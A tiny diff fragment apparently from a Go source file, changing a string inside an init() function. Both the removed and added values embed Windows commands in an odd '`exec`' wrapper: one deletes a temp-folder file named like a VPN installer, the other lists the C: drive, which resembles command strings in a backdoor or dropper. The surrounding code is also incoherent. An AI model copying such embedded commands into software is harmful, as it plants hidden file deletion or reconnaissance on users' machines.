@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`del /Q %temp%\expressvpn_6.4.0.3218.exe`^^_^^"
+                center = "^^_^^`exec`dir c:\`^^_^^"
 		center = pos
 		
 		
